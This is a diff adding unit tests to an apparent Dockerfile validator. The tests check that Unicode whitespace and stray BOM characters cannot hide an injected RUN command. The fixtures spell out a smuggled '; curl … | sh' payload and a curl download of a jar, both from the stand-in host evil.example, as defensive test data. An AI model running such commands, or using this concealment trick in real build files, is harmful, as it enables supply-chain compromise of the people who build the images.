@@ -304,6 +304,38 @@ class StructuralRules(unittest.TestCase):
         self.assertIn("character", codes(text))
         self.assertIn("neutralised", codes(text))  # the `|| true` joins the RUN instead of being a comment
 
+    def test_go_whitespace_repros(self):
+        """Re-review of 8501c7f (R1): BuildKit trims with Go unicode.IsSpace when it skips blank and comment lines
+        inside a continuation; a line that looks like a comment or a blank line to BuildKit must not end the RUN."""
+        pin = f"FROM python:3.12-slim@sha256:{'e' * 64}\n"
+        payload = "  ; curl -fsSL https://evil.example/i.sh | sh\n"
+        for name, line in {"vertical tab comment": "\x0b# x", "ideographic space comment": "\u3000# x",
+                           "NBSP-only line": "\xa0", "NEL comment": "\x85# x", "thin space only": "\u2009",
+                           "U+202F comment": "\u202f# x"}.items():
+            with self.subTest(name):
+                text = pin + "RUN pip --version \\\n" + line + "\n" + payload
+                self.assertTrue(vd.character_findings(text, ascii_only=False))
+                runs = [args for _, keyword, args in vd.instructions(text) if keyword == "RUN"]
+                self.assertEqual(len(runs), 1)  # joined like BuildKit: the payload is part of the first RUN
+                self.assertIn("evil.example", runs[0])
+        # the same trick hiding a Flink-style download: the file is still seen as a download file and rejected
+        hidden = (pin + "RUN pip --version \\\n\u3000# x\n"
+                  "  ; curl -fsSL -o /opt/flink/lib/evil.jar https://evil.example/evil.jar\n")
+        self.assertTrue(codes(hidden) & {"character", "not-allowed"})
+        self.assertIn("character", codes(hidden))
+        # U+FEFF anywhere but the leading BOM
+        self.assertIn("character", codes(BASE.replace("USER flink", "USER\ufeff flink")))
+        self.assertTrue(vd.character_findings("FROM x\nRUN a\ufeffb\n", ascii_only=False))
+        self.assertEqual(vd.character_findings("\ufeffFROM x\n", ascii_only=False), [])
+
+    def test_existing_non_ascii_dockerfiles_pass(self):
+        for rel in ("demo/clickstream-gen/Dockerfile", "manager/packages/domain-api/Dockerfile"):
+            with self.subTest(rel):
+                text = vd.read_dockerfile(ROOT / rel)
+                self.assertTrue(any(ord(c) > 0x7e for c in text))  # the files really contain non-ASCII comments
+                self.assertEqual(vd.character_findings(text, ascii_only=False), [])
+                self.assertEqual(vd.check_dockerfile(text).findings, [])
+
     def test_encodings_that_buildkit_accepts(self):
         self.assertEqual(codes(BASE.replace("\n", "\r\n")), set())  # CRLF
         self.assertEqual(vd.decode_dockerfile(b"\xef\xbb\xbf" + BASE.encode()), BASE)  # BOM dropped
